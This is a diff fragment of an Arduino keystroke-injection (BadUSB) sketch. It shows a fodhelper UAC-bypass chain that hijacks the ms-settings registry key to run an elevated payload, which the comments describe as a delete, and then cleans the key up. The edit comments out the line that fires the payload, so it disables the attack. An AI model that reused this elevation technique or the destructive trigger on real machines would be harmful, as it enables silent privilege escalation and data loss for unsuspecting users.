@@ -81,9 +81,8 @@ void loop() {
     runDlg("REG ADD \"HKCU\\SOFTWARE\\CLASSES\\MS-SETTINGS\\SHELL\\OPEN\\COMMAND\" /V DELEGATEEXECUTE /D \"\" /F");
 
     // Step 3: fodhelper auto-elevates -> runs payload, NO UAC
-    // ⛔ THIS LINE TRIGGERS THE PAYLOAD — comment to disable:
+    // ⛔ TO EXECUTE: uncomment the line below (this triggers the delete!)
     // runDlg("FODHELPER.EXE");
-    runDlg("FODHELPER.EXE");
 
     // Step 4: cleanup the hijacked key
     DigiKeyboard.delay(8000);
